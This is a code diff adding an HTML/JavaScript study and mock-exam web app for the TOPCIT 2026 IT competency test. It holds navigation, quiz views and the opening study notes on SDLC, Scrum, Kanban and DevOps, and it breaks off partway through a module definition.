@@ -1,0 +1,2654 @@
+<!DOCTYPE html>
+<html lang="en" class="scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>TOPCIT 2026 - YANGHON MASLIAN REVIEWER</title>
+  <!-- Tailwind CSS via CDN -->
+  <script src="https://cdn.tailwindcss.com"></script>
+  <!-- Google Fonts: Inter & JetBrains Mono -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+  <!-- Font Awesome for clean academic/tech icons -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css" />
+
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace'],
+          },
+          colors: {
+            brand: {
+              50: '#eff6ff',
+              100: '#dbeafe',
+              500: '#3b82f6',
+              600: '#2563eb',
+              700: '#1d4ed8',
+              800: '#1e40af',
+              900: '#0f172a',
+            }
+          }
+        }
+      }
+    }
+  </script>
+  <style>
+    /* Custom scrollbar and subtle transitions */
+    ::-webkit-scrollbar { width: 7px; height: 7px; }
+    ::-webkit-scrollbar-track { background: transparent; }
+    ::-webkit-scrollbar-thumb { background: #94a3b8; border-radius: 9999px; }
+    .dark ::-webkit-scrollbar-thumb { background: #475569; }
+    pre code { font-family: 'JetBrains Mono', monospace; }
+    .glass-card { transition: transform 0.15s ease, box-shadow 0.15s ease; }
+  </style>
+</head>
+<body class="bg-slate-50 text-slate-800 dark:bg-slate-950 dark:text-slate-100 font-sans antialiased selection:bg-blue-600 selection:text-white">
+
+  <!-- Mobile Header -->
+  <header class="lg:hidden sticky top-0 z-40 bg-slate-900 text-white px-4 py-3 flex items-center justify-between shadow-md">
+    <div class="flex items-center gap-2.5">
+      <button id="mobile-menu-btn" class="p-2 rounded-lg bg-slate-800 hover:bg-slate-700 text-slate-200" aria-label="Open Navigation">
+        <i class="fa-solid fa-bars text-lg"></i>
+      </button>
+      <div>
+        <span class="font-extrabold tracking-tight text-sm sm:text-base">TOPCIT 2026 - <span class="text-blue-400">YANGHON MASLIAN</span></span>
+        <span class="block text-[10px] text-slate-400 uppercase tracking-wider">Reviewer & Exam Engine</span>
+      </div>
+    </div>
+    <div class="flex items-center gap-2">
+      <button onclick="switchMainView('quiz-setup')" class="px-3 py-1.5 rounded-lg bg-blue-600 hover:bg-blue-500 text-xs font-semibold shadow">
+        <i class="fa-solid fa-pen-to-square mr-1"></i> Quiz
+      </button>
+      <button id="theme-toggle-mobile" class="p-2 rounded-lg bg-slate-800 hover:bg-slate-700 text-amber-400" aria-label="Toggle Dark Mode">
+        <i class="fa-solid fa-moon"></i>
+      </button>
+    </div>
+  </header>
+
+  <!-- Sidebar Overlay (Mobile) -->
+  <div id="sidebar-backdrop" class="fixed inset-0 bg-black/60 z-40 hidden lg:hidden backdrop-blur-xs"></div>
+
+  <div class="flex min-h-screen">
+    <!-- Left Navigation Sidebar -->
+    <aside id="sidebar" class="fixed lg:sticky top-0 left-0 z-50 h-screen w-72 bg-slate-900 text-slate-200 flex flex-col border-r border-slate-800 transform -translate-x-full lg:translate-x-0 transition-transform duration-200 ease-in-out shrink-0">
+      <!-- Brand Header -->
+      <div class="p-5 border-b border-slate-800 flex items-center justify-between">
+        <div class="flex items-center gap-3">
+          <div class="w-10 h-10 rounded-xl bg-gradient-to-br from-blue-500 to-indigo-600 flex items-center justify-center text-white font-extrabold text-lg shadow-lg shadow-blue-600/30 shrink-0">
+            YM
+          </div>
+          <div>
+            <h1 class="font-extrabold text-white text-base leading-tight tracking-tight">TOPCIT 2026</h1>
+            <p class="text-[11px] text-blue-400 font-bold tracking-wide uppercase">Yanghon Maslian Reviewer</p>
+          </div>
+        </div>
+        <button id="close-sidebar-btn" class="lg:hidden text-slate-400 hover:text-white p-1.5">
+          <i class="fa-solid fa-xmark text-lg"></i>
+        </button>
+      </div>
+
+      <!-- Overall Readiness Progress Card -->
+      <div class="p-4 mx-3 mt-4 rounded-xl bg-slate-800/80 border border-slate-700/80">
+        <div class="flex items-center justify-between text-xs mb-1.5">
+          <span class="font-semibold text-slate-300">Study Readiness</span>
+          <span id="readiness-percent" class="font-bold text-blue-400">0%</span>
+        </div>
+        <div class="w-full h-2 bg-slate-700 rounded-full overflow-hidden">
+          <div id="readiness-bar" class="h-full bg-gradient-to-r from-blue-500 to-emerald-400 transition-all duration-300" style="width: 0%"></div>
+        </div>
+        <div class="flex items-center justify-between mt-2 text-[11px] text-slate-400">
+          <span id="readiness-count">0 / 18 Modules Reviewed</span>
+          <button onclick="resetProgressConfirm()" class="text-slate-400 hover:text-rose-400 underline">Reset</button>
+        </div>
+      </div>
+
+      <!-- Navigation Links -->
+      <nav class="flex-1 overflow-y-auto px-3 py-4 space-y-1 text-sm">
+        <div class="px-3 pb-1 text-[11px] font-bold uppercase tracking-wider text-slate-500">Core Modes</div>
+        <button onclick="switchMainView('reviewer')" id="nav-btn-reviewer" class="nav-main-btn w-full flex items-center gap-3 px-3 py-2.5 rounded-xl font-medium bg-blue-600 text-white shadow-sm">
+          <i class="fa-solid fa-book-open w-5 text-center"></i>
+          <span>Study Reviewer</span>
+        </button>
+        <button onclick="switchMainView('quiz-setup')" id="nav-btn-quiz" class="nav-main-btn w-full flex items-center gap-3 px-3 py-2.5 rounded-xl font-medium text-slate-300 hover:bg-slate-800 hover:text-white transition">
+          <i class="fa-solid fa-clipboard-question w-5 text-center text-amber-400"></i>
+          <span>Mock Exam & Quizzes</span>
+        </button>
+        <button onclick="switchMainView('history')" id="nav-btn-history" class="nav-main-btn w-full flex items-center gap-3 px-3 py-2.5 rounded-xl font-medium text-slate-300 hover:bg-slate-800 hover:text-white transition">
+          <i class="fa-solid fa-chart-line w-5 text-center text-emerald-400"></i>
+          <span>Exam Analytics & History</span>
+        </button>
+
+        <div class="px-3 pt-5 pb-1 text-[11px] font-bold uppercase tracking-wider text-slate-500">TOPCIT 2026 Domains</div>
+        <button onclick="jumpToDomain('SD')" class="domain-nav-item w-full flex items-center justify-between px-3 py-2 rounded-lg text-slate-300 hover:bg-slate-800 hover:text-white transition text-left">
+          <span class="flex items-center gap-2.5 truncate"><i class="fa-solid fa-code text-blue-400 w-4"></i> 1. Software Dev</span>
+          <span id="badge-SD" class="text-[10px] px-1.5 py-0.5 rounded bg-slate-800 text-slate-400 font-mono">0/4</span>
+        </button>
+        <button onclick="jumpToDomain('DB')" class="domain-nav-item w-full flex items-center justify-between px-3 py-2 rounded-lg text-slate-300 hover:bg-slate-800 hover:text-white transition text-left">
+          <span class="flex items-center gap-2.5 truncate"><i class="fa-solid fa-database text-purple-400 w-4"></i> 2. Database & Data</span>
+          <span id="badge-DB" class="text-[10px] px-1.5 py-0.5 rounded bg-slate-800 text-slate-400 font-mono">0/4</span>
+        </button>
+        <button onclick="jumpToDomain('SEC')" class="domain-nav-item w-full flex items-center justify-between px-3 py-2 rounded-lg text-slate-300 hover:bg-slate-800 hover:text-white transition text-left">
+          <span class="flex items-center gap-2.5 truncate"><i class="fa-solid fa-shield-halved text-rose-400 w-4"></i> 3. Network & Security</span>
+          <span id="badge-SEC" class="text-[10px] px-1.5 py-0.5 rounded bg-slate-800 text-slate-400 font-mono">0/4</span>
+        </button>
+        <button onclick="jumpToDomain('BIZ')" class="domain-nav-item w-full flex items-center justify-between px-3 py-2 rounded-lg text-slate-300 hover:bg-slate-800 hover:text-white transition text-left">
+          <span class="flex items-center gap-2.5 truncate"><i class="fa-solid fa-briefcase text-amber-400 w-4"></i> 4. IT Business & Mgmt</span>
+          <span id="badge-BIZ" class="text-[10px] px-1.5 py-0.5 rounded bg-slate-800 text-slate-400 font-mono">0/4</span>
+        </button>
+        <button onclick="jumpToDomain('INT')" class="domain-nav-item w-full flex items-center justify-between px-3 py-2 rounded-lg text-slate-300 hover:bg-slate-800 hover:text-white transition text-left">
+          <span class="flex items-center gap-2.5 truncate"><i class="fa-solid fa-puzzle-piece text-emerald-400 w-4"></i> 5. Integrative Cases</span>
+          <span id="badge-INT" class="text-[10px] px-1.5 py-0.5 rounded bg-slate-800 text-slate-400 font-mono">0/2</span>
+        </button>
+      </nav>
+
+      <!-- Sidebar Footer -->
+      <div class="p-4 border-t border-slate-800 flex items-center justify-between text-xs text-slate-400">
+        <span class="truncate pr-2">© Yanghon Maslian</span>
+        <button id="theme-toggle-desktop" class="px-2.5 py-1.5 rounded-lg bg-slate-800 hover:bg-slate-700 text-slate-200 flex items-center gap-1.5 transition shrink-0">
+          <i class="fa-solid fa-moon text-amber-400"></i>
+          <span id="theme-label">Dark</span>
+        </button>
+      </div>
+    </aside>
+
+    <!-- Main Content Workspace -->
+    <main class="flex-1 min-w-0 max-w-6xl mx-auto px-4 sm:px-6 lg:px-10 py-6 lg:py-8">
+
+      <!-- ==================== VIEW 1: STUDY REVIEWER ==================== -->
+      <section id="view-reviewer" class="space-y-6">
+        <!-- Hero Banner -->
+        <div class="rounded-2xl bg-gradient-to-r from-slate-900 via-blue-950 to-slate-900 text-white p-6 sm:p-8 shadow-xl border border-slate-800 relative overflow-hidden">
+          <div class="relative z-10 max-w-3xl">
+            <div class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-blue-500/20 border border-blue-400/30 text-blue-300 text-xs font-semibold mb-3">
+              <i class="fa-solid fa-graduation-cap"></i> Official 2026 Competency Syllabus Coverage
+            </div>
+            <h2 class="text-2xl sm:text-3xl font-extrabold tracking-tight mb-2">TOPCIT 2026 - YANGHON MASLIAN REVIEWER</h2>
+            <p class="text-slate-300 text-sm sm:text-base leading-relaxed">
+              Master both Technical and Business competency areas—from Software Architecture, SQL/Database Normalization, and Network Security to IT Project Management, ITIL, and Integrative Problem-Solving.
+            </p>
+            <div class="mt-5 flex flex-wrap gap-3">
+              <button onclick="switchMainView('quiz-setup')" class="px-4 py-2.5 rounded-xl bg-blue-600 hover:bg-blue-500 text-white font-semibold text-sm shadow-lg shadow-blue-600/30 transition flex items-center gap-2">
+                <i class="fa-solid fa-play"></i> Launch Mock Exam
+              </button>
+              <button onclick="expandAllModules(true)" class="px-4 py-2.5 rounded-xl bg-white/10 hover:bg-white/20 text-white font-medium text-sm transition">
+                Expand All Notes
+              </button>
+              <button onclick="expandAllModules(false)" class="px-4 py-2.5 rounded-xl bg-white/10 hover:bg-white/20 text-white font-medium text-sm transition">
+                Collapse All
+              </button>
+            </div>
+          </div>
+        </div>
+
+        <!-- Search & Domain Filter Bar -->
+        <div class="bg-white dark:bg-slate-900 p-4 rounded-2xl shadow-sm border border-slate-200 dark:border-slate-800 flex flex-col md:flex-row gap-3 items-stretch md:items-center justify-between sticky top-14 lg:top-3 z-30">
+          <div class="relative flex-1">
+            <i class="fa-solid fa-magnifying-glass absolute left-3.5 top-1/2 -translate-y-1/2 text-slate-400"></i>
+            <input type="text" id="reviewer-search" placeholder="Search concepts, SQL commands, formulas, UML, OWASP, CPI/SPI..."
+              class="w-full pl-10 pr-4 py-2.5 rounded-xl bg-slate-100 dark:bg-slate-800 border border-transparent focus:border-blue-500 focus:bg-white dark:focus:bg-slate-950 text-sm outline-none transition" />
+          </div>
+          <div class="flex flex-wrap gap-1.5" id="domain-filter-pills">
+            <button data-domain="ALL" class="filter-pill active px-3 py-1.5 rounded-lg text-xs font-semibold bg-blue-600 text-white">All Domains</button>
+            <button data-domain="SD" class="filter-pill px-3 py-1.5 rounded-lg text-xs font-semibold bg-slate-100 dark:bg-slate-800 text-slate-700 dark:text-slate-300 hover:bg-slate-200 dark:hover:bg-slate-700">1. Software</button>
+            <button data-domain="DB" class="filter-pill px-3 py-1.5 rounded-lg text-xs font-semibold bg-slate-100 dark:bg-slate-800 text-slate-700 dark:text-slate-300 hover:bg-slate-200 dark:hover:bg-slate-700">2. Database</button>
+            <button data-domain="SEC" class="filter-pill px-3 py-1.5 rounded-lg text-xs font-semibold bg-slate-100 dark:bg-slate-800 text-slate-700 dark:text-slate-300 hover:bg-slate-200 dark:hover:bg-slate-700">3. Security</button>
+            <button data-domain="BIZ" class="filter-pill px-3 py-1.5 rounded-lg text-xs font-semibold bg-slate-100 dark:bg-slate-800 text-slate-700 dark:text-slate-300 hover:bg-slate-200 dark:hover:bg-slate-700">4. IT Business</button>
+            <button data-domain="INT" class="filter-pill px-3 py-1.5 rounded-lg text-xs font-semibold bg-slate-100 dark:bg-slate-800 text-slate-700 dark:text-slate-300 hover:bg-slate-200 dark:hover:bg-slate-700">5. Integrative</button>
+          </div>
+        </div>
+
+        <!-- Study Modules Container (Dynamically Rendered) -->
+        <div id="reviewer-modules-container" class="space-y-8"></div>
+      </section>
+
+      <!-- ==================== VIEW 2: QUIZ / MOCK EXAM SETUP ==================== -->
+      <section id="view-quiz-setup" class="hidden space-y-6">
+        <div class="bg-white dark:bg-slate-900 rounded-2xl p-6 sm:p-8 border border-slate-200 dark:border-slate-800 shadow-sm">
+          <div class="max-w-2xl">
+            <span class="text-xs font-bold uppercase tracking-wider text-blue-600 dark:text-blue-400">Diagnostic Assessment • Yanghon Maslian</span>
+            <h2 class="text-2xl sm:text-3xl font-extrabold mt-1">TOPCIT 2026 - YANGHON MASLIAN Exam Center</h2>
+            <p class="text-slate-600 dark:text-slate-400 text-sm mt-2">
+              Choose a full cross-domain mock exam or target a specific competency area. Every question includes deep distractor analysis explaining <strong>why</strong> wrong choices fail and links back to the exact study notes.
+            </p>
+          </div>
+
+          <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-4 mt-6">
+            <!-- Full Mock Exam Card -->
+            <div class="p-5 rounded-2xl border-2 border-blue-600 bg-blue-50/50 dark:bg-blue-950/20 flex flex-col justify-between">
+              <div>
+                <div class="flex items-center justify-between mb-2">
+                  <span class="px-2.5 py-0.5 rounded-full text-xs font-bold bg-blue-600 text-white">RECOMMENDED</span>
+                  <span class="text-xs font-mono text-slate-500 dark:text-slate-400">35 Questions</span>
+                </div>
+                <h3 class="font-bold text-lg">Full TOPCIT 2026 Mock Exam</h3>
+                <p class="text-xs text-slate-600 dark:text-slate-400 mt-1.5 leading-relaxed">
+                  Comprehensive exam spanning Software Dev, Database/SQL, Network Security, IT Business/PM, and Integrative Troubleshooting.
+                </p>
+              </div>
+              <div class="mt-5 pt-4 border-t border-blue-200/60 dark:border-blue-800/40 flex items-center justify-between gap-2">
+                <label class="flex items-center gap-1.5 text-xs font-medium cursor-pointer">
+                  <input type="checkbox" id="mock-timer-toggle" checked class="rounded text-blue-600" />
+                  <span>45-Min Timer</span>
+                </label>
+                <button onclick="startQuiz('ALL', document.getElementById('mock-timer-toggle').checked)" class="px-4 py-2 rounded-xl bg-blue-600 hover:bg-blue-500 text-white text-xs font-bold shadow transition">
+                  Start Full Exam
+                </button>
+              </div>
+            </div>
+
+            <!-- Domain 1 Quiz -->
+            <div class="p-5 rounded-2xl border border-slate-200 dark:border-slate-800 bg-slate-50/50 dark:bg-slate-800/40 flex flex-col justify-between">
+              <div>
+                <div class="flex items-center justify-between mb-2">
+                  <span class="w-8 h-8 rounded-lg bg-blue-100 dark:bg-blue-900/50 text-blue-600 dark:text-blue-400 flex items-center justify-center"><i class="fa-solid fa-code"></i></span>
+                  <span class="text-xs font-mono text-slate-500">8 Questions</span>
+                </div>
+                <h3 class="font-bold text-base">Domain 1: Software Development</h3>
+                <p class="text-xs text-slate-600 dark:text-slate-400 mt-1">SDLC, Agile/Scrum, UML, Design Patterns, Big-O, OOP & Testing.</p>
+              </div>
+              <button onclick="startQuiz('SD', false)" class="mt-4 w-full py-2 rounded-xl bg-slate-900 dark:bg-slate-700 hover:bg-blue-600 text-white text-xs font-semibold transition">
+                Practice Domain 1
+              </button>
+            </div>
+
+            <!-- Domain 2 Quiz -->
+            <div class="p-5 rounded-2xl border border-slate-200 dark:border-slate-800 bg-slate-50/50 dark:bg-slate-800/40 flex flex-col justify-between">
+              <div>
+                <div class="flex items-center justify-between mb-2">
+                  <span class="w-8 h-8 rounded-lg bg-purple-100 dark:bg-purple-900/50 text-purple-600 dark:text-purple-400 flex items-center justify-center"><i class="fa-solid fa-database"></i></span>
+                  <span class="text-xs font-mono text-slate-500">8 Questions</span>
+                </div>
+                <h3 class="font-bold text-base">Domain 2: Database & Data</h3>
+                <p class="text-xs text-slate-600 dark:text-slate-400 mt-1">Normalization (1NF–BCNF), Complex SQL, ACID, Locking, NoSQL & OLAP.</p>
+              </div>
+              <button onclick="startQuiz('DB', false)" class="mt-4 w-full py-2 rounded-xl bg-slate-900 dark:bg-slate-700 hover:bg-purple-600 text-white text-xs font-semibold transition">
+                Practice Domain 2
+              </button>
+            </div>
+
+            <!-- Domain 3 Quiz -->
+            <div class="p-5 rounded-2xl border border-slate-200 dark:border-slate-800 bg-slate-50/50 dark:bg-slate-800/40 flex flex-col justify-between">
+              <div>
+                <div class="flex items-center justify-between mb-2">
+                  <span class="w-8 h-8 rounded-lg bg-rose-100 dark:bg-rose-900/50 text-rose-600 dark:text-rose-400 flex items-center justify-center"><i class="fa-solid fa-shield-halved"></i></span>
+                  <span class="text-xs font-mono text-slate-500">8 Questions</span>
+                </div>
+                <h3 class="font-bold text-base">Domain 3: Network & Security</h3>
+                <p class="text-xs text-slate-600 dark:text-slate-400 mt-1">OSI/TCP-IP, Subnetting, AES/RSA/PKI, JWT, OWASP Top 10 & Zero Trust.</p>
+              </div>
+              <button onclick="startQuiz('SEC', false)" class="mt-4 w-full py-2 rounded-xl bg-slate-900 dark:bg-slate-700 hover:bg-rose-600 text-white text-xs font-semibold transition">
+                Practice Domain 3
+              </button>
+            </div>
+
+            <!-- Domain 4 Quiz -->
+            <div class="p-5 rounded-2xl border border-slate-200 dark:border-slate-800 bg-slate-50/50 dark:bg-slate-800/40 flex flex-col justify-between">
+              <div>
+                <div class="flex items-center justify-between mb-2">
+                  <span class="w-8 h-8 rounded-lg bg-amber-100 dark:bg-amber-900/50 text-amber-600 dark:text-amber-400 flex items-center justify-center"><i class="fa-solid fa-briefcase"></i></span>
+                  <span class="text-xs font-mono text-slate-500">7 Questions</span>
+                </div>
+                <h3 class="font-bold text-base">Domain 4: IT Business & Mgmt</h3>
+                <p class="text-xs text-slate-600 dark:text-slate-400 mt-1">ERP/SCM, Cloud Models, CPM/PERT, EVM (CPI/SPI), ITIL v4 & Licensing.</p>
+              </div>
+              <button onclick="startQuiz('BIZ', false)" class="mt-4 w-full py-2 rounded-xl bg-slate-900 dark:bg-slate-700 hover:bg-amber-600 text-white text-xs font-semibold transition">
+                Practice Domain 4
+              </button>
+            </div>
+
+            <!-- Domain 5 Quiz -->
+            <div class="p-5 rounded-2xl border border-slate-200 dark:border-slate-800 bg-slate-50/50 dark:bg-slate-800/40 flex flex-col justify-between">
+              <div>
+                <div class="flex items-center justify-between mb-2">
+                  <span class="w-8 h-8 rounded-lg bg-emerald-100 dark:bg-emerald-900/50 text-emerald-600 dark:text-emerald-400 flex items-center justify-center"><i class="fa-solid fa-puzzle-piece"></i></span>
+                  <span class="text-xs font-mono text-slate-500">4 Questions</span>
+                </div>
+                <h3 class="font-bold text-base">Domain 5: Integrative Cases</h3>
+                <p class="text-xs text-slate-600 dark:text-slate-400 mt-1">Multi-domain practical debugging, SQL anomaly fixes, and incident response.</p>
+              </div>
+              <button onclick="startQuiz('INT', false)" class="mt-4 w-full py-2 rounded-xl bg-slate-900 dark:bg-slate-700 hover:bg-emerald-600 text-white text-xs font-semibold transition">
+                Practice Domain 5
+              </button>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- ==================== VIEW 3: ACTIVE QUIZ RUNNER ==================== -->
+      <section id="view-quiz-active" class="hidden space-y-5">
+        <!-- Top Quiz Bar -->
+        <div class="bg-white dark:bg-slate-900 p-4 rounded-2xl border border-slate-200 dark:border-slate-800 shadow-sm flex flex-wrap items-center justify-between gap-4 sticky top-14 lg:top-3 z-30">
+          <div>
+            <span id="quiz-mode-badge" class="text-xs font-bold uppercase tracking-wider text-blue-600 dark:text-blue-400">Full Mock Exam</span>
+            <h3 id="quiz-progress-label" class="font-bold text-base">Question 1 of 35</h3>
+          </div>
+          <div class="flex items-center gap-3">
+            <div id="quiz-timer-box" class="hidden px-3 py-1.5 rounded-xl bg-amber-50 dark:bg-amber-950/50 border border-amber-200 dark:border-amber-800 text-amber-700 dark:text-amber-300 font-mono text-sm font-bold flex items-center gap-2">
+              <i class="fa-regular fa-clock"></i>
+              <span id="quiz-timer-display">45:00</span>
+            </div>
+            <button onclick="confirmQuitQuiz()" class="px-3 py-1.5 rounded-xl bg-slate-100 dark:bg-slate-800 hover:bg-rose-100 dark:hover:bg-rose-950 text-slate-600 dark:text-slate-300 hover:text-rose-600 text-xs font-semibold transition">
+              Exit
+            </button>
+          </div>
+        </div>
+
+        <!-- Progress Bar & Question Navigator -->
+        <div class="bg-white dark:bg-slate-900 p-4 rounded-2xl border border-slate-200 dark:border-slate-800 shadow-sm">
+          <div class="w-full h-2 bg-slate-100 dark:bg-slate-800 rounded-full overflow-hidden mb-3">
+            <div id="quiz-progress-bar" class="h-full bg-blue-600 transition-all duration-200" style="width: 5%"></div>
+          </div>
+          <div id="question-palette" class="flex flex-wrap gap-1.5"></div>
+        </div>
+
+        <!-- Active Question Card -->
+        <div id="question-card" class="bg-white dark:bg-slate-900 p-6 sm:p-8 rounded-2xl border border-slate-200 dark:border-slate-800 shadow-sm space-y-6">
+          <!-- Populated dynamically -->
+        </div>
+
+        <!-- Quiz Navigation Controls -->
+        <div class="flex items-center justify-between gap-3">
+          <button id="prev-q-btn" onclick="navigateQuestion(-1)" class="px-5 py-2.5 rounded-xl bg-white dark:bg-slate-900 border border-slate-200 dark:border-slate-800 hover:bg-slate-100 dark:hover:bg-slate-800 font-semibold text-sm transition disabled:opacity-40">
+            <i class="fa-solid fa-arrow-left mr-1.5"></i> Previous
+          </button>
+          <div class="flex items-center gap-3">
+            <button id="next-q-btn" onclick="navigateQuestion(1)" class="px-5 py-2.5 rounded-xl bg-slate-900 dark:bg-slate-700 hover:bg-slate-800 text-white font-semibold text-sm transition">
+              Next <i class="fa-solid fa-arrow-right ml-1.5"></i>
+            </button>
+            <button id="submit-quiz-btn" onclick="submitQuiz()" class="px-6 py-2.5 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white font-bold text-sm shadow-lg shadow-emerald-600/20 transition">
+              <i class="fa-solid fa-check-double mr-1.5"></i> Submit & Grade Exam
+            </button>
+          </div>
+        </div>
+      </section>
+
+      <!-- ==================== VIEW 4: POST-QUIZ DIAGNOSTIC RESULTS ==================== -->
+      <section id="view-quiz-results" class="hidden space-y-6">
+        <!-- Score Summary Hero -->
+        <div id="results-summary-card" class="bg-white dark:bg-slate-900 rounded-2xl p-6 sm:p-8 border border-slate-200 dark:border-slate-800 shadow-sm">
+          <!-- Dynamically populated -->
+        </div>
+
+        <!-- Filter & Retake Action Bar -->
+        <div class="bg-white dark:bg-slate-900 p-4 rounded-2xl border border-slate-200 dark:border-slate-800 shadow-sm flex flex-wrap items-center justify-between gap-3">
+          <div class="flex flex-wrap gap-2">
+            <button onclick="filterResultsView('ALL')" id="res-filter-ALL" class="res-filter-btn px-3.5 py-2 rounded-xl text-xs font-bold bg-blue-600 text-white">All Questions</button>
+            <button onclick="filterResultsView('WRONG')" id="res-filter-WRONG" class="res-filter-btn px-3.5 py-2 rounded-xl text-xs font-bold bg-slate-100 dark:bg-slate-800 text-rose-600 dark:text-rose-400">Incorrect Only</button>
+            <button onclick="filterResultsView('CORRECT')" id="res-filter-CORRECT" class="res-filter-btn px-3.5 py-2 rounded-xl text-xs font-bold bg-slate-100 dark:bg-slate-800 text-emerald-600 dark:text-emerald-400">Correct Only</button>
+          </div>
+          <div class="flex flex-wrap gap-2">
+            <button id="retake-wrong-btn" onclick="retakeWrongAnswers()" class="px-4 py-2 rounded-xl bg-rose-600 hover:bg-rose-500 text-white text-xs font-bold shadow transition flex items-center gap-1.5">
+              <i class="fa-solid fa-rotate-right"></i> Retake Wrong Answers Only
+            </button>
+            <button onclick="switchMainView('quiz-setup')" class="px-4 py-2 rounded-xl bg-slate-800 hover:bg-slate-700 text-white text-xs font-semibold transition">
+              New Quiz
+            </button>
+          </div>
+        </div>
+
+        <!-- Detailed Question-by-Question Diagnostic List -->
+        <div id="results-breakdown-list" class="space-y-5"></div>
+      </section>
+
+      <!-- ==================== VIEW 5: EXAM ANALYTICS & HISTORY ==================== -->
+      <section id="view-history" class="hidden space-y-6">
+        <div class="bg-white dark:bg-slate-900 rounded-2xl p-6 sm:p-8 border border-slate-200 dark:border-slate-800 shadow-sm">
+          <div class="flex items-center justify-between flex-wrap gap-3 mb-6">
+            <div>
+              <h2 class="text-2xl font-extrabold">Exam Performance & Attempt History</h2>
+              <p class="text-sm text-slate-500 dark:text-slate-400 mt-1">Saved locally in your browser so you can track TOPCIT 2026 readiness over time.</p>
+            </div>
+            <button onclick="clearHistoryConfirm()" class="px-3.5 py-2 rounded-xl border border-rose-200 dark:border-rose-900 text-rose-600 dark:text-rose-400 hover:bg-rose-50 dark:hover:bg-rose-950 text-xs font-semibold transition">
+              Clear History
+            </button>
+          </div>
+          <div id="history-container" class="space-y-4"></div>
+        </div>
+      </section>
+
+    </main>
+  </div>
+
+  <!-- Custom Non-Blocking Modal / Toast Notification -->
+  <div id="custom-modal" class="fixed inset-0 z-50 hidden items-center justify-center bg-black/60 backdrop-blur-xs p-4">
+    <div class="bg-white dark:bg-slate-900 border border-slate-200 dark:border-slate-800 rounded-2xl max-w-md w-full p-6 shadow-2xl space-y-4">
+      <h3 id="modal-title" class="text-lg font-bold">Confirm Action</h3>
+      <p id="modal-message" class="text-sm text-slate-600 dark:text-slate-300 leading-relaxed"></p>
+      <div class="flex justify-end gap-2.5 pt-2">
+        <button id="modal-cancel" class="px-4 py-2 rounded-xl bg-slate-100 dark:bg-slate-800 hover:bg-slate-200 text-sm font-semibold">Cancel</button>
+        <button id="modal-confirm" class="px-4 py-2 rounded-xl bg-blue-600 hover:bg-blue-500 text-white text-sm font-semibold">Confirm</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    /* ============================================================================
+       1. COMPLETE TOPCIT 2026 STUDY REVIEWER DATABASE
+       Covers all 5 official TOPCIT competency areas with deep technical notes,
+       code/SQL examples, comparison tables, formulas, and TOPCIT Trap Alerts.
+    ============================================================================ */
+    const STUDY_MODULES = [
+      // -------------------- DOMAIN 1: SOFTWARE DEVELOPMENT --------------------
+      {
+        id: "SD-1",
+        domain: "SD",
+        domainName: "Domain 1: Software Development",
+        title: "1.1 Software Engineering, SDLC & DevOps",
+        subtitle: "Waterfall, Agile (Scrum/Kanban), CI/CD Pipelines & Software Quality",
+        tags: ["SDLC", "Agile", "Scrum", "Waterfall", "DevOps", "CI/CD", "Sprint", "Backlog"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <p><strong>Software Development Life Cycle (SDLC)</strong> defines structured phases: <em>Requirements Analysis → System Design → Implementation → Testing → Deployment → Maintenance</em>.</p>
+            <div class="overflow-x-auto">
+              <table class="w-full text-left border-collapse rounded-xl overflow-hidden border border-slate-200 dark:border-slate-700 text-xs">
+                <thead class="bg-slate-100 dark:bg-slate-800 font-bold">
+                  <tr>
+                    <th class="p-3 border-b dark:border-slate-700">Methodology</th>
+                    <th class="p-3 border-b dark:border-slate-700">Core Characteristics</th>
+                    <th class="p-3 border-b dark:border-slate-700">Best Use Case</th>
+                  </tr>
+                </thead>
+                <tbody class="divide-y divide-slate-200 dark:divide-slate-800">
+                  <tr>
+                    <td class="p-3 font-semibold">Waterfall</td>
+                    <td class="p-3">Sequential phases, heavy upfront documentation, rigid change control.</td>
+                    <td class="p-3">Fixed requirements, safety-critical/government contracts.</td>
+                  </tr>
+                  <tr>
+                    <td class="p-3 font-semibold">Agile (Scrum)</td>
+                    <td class="p-3">Iterative 1–4 week Sprints, Product Owner, Scrum Master, Daily Stand-up, Sprint Retrospective.</td>
+                    <td class="p-3">Evolving business needs, rapid customer feedback loops.</td>
+                  </tr>
+                  <tr>
+                    <td class="p-3 font-semibold">Kanban</td>
+                    <td class="p-3">Continuous flow, visual board, strict <strong>WIP (Work-In-Progress) limits</strong>, no fixed sprint length.</td>
+                    <td class="p-3">Maintenance, IT operations, continuous support queues.</td>
+                  </tr>
+                  <tr>
+                    <td class="p-3 font-semibold">DevOps & CI/CD</td>
+                    <td class="p-3"><strong>CI</strong> (auto build & unit test on commit); <strong>CD</strong> (auto staging/production release); Infrastructure as Code (IaC).</td>
+                    <td class="p-3">Cloud-native microservices requiring rapid, reliable releases.</td>
+                  </tr>
+                </tbody>
+              </table>
+            </div>
+            <div class="p-3.5 rounded-xl bg-amber-50 dark:bg-amber-950/40 border border-amber-200 dark:border-amber-800/70 text-amber-900 dark:text-amber-200">
+              <strong class="flex items-center gap-1.5 text-xs uppercase tracking-wider mb-1"><i class="fa-solid fa-triangle-exclamation text-amber-500"></i> TOPCIT Trap Alert: Scrum Roles</strong>
+              The <strong>Product Owner</strong> prioritizes the Product Backlog (maximizes business value). The <strong>Scrum Master</strong> removes impediments and enforces Scrum rules—they are <em>NOT</em> a traditional project manager assigning tasks!
+            </div>
+          </div>
+        `
+      },
+      {
+        id: "SD-2",
+        domain: "SD",
+        domainName: "Domain 1: Software Development",
+        title: "1.2 Requirements Engineering, UML 2.5 & GoF Design Patterns",
+        subtitle: "Functional vs Non-Functional Requirements, Behavioral/Structural UML & Core Design Patterns",
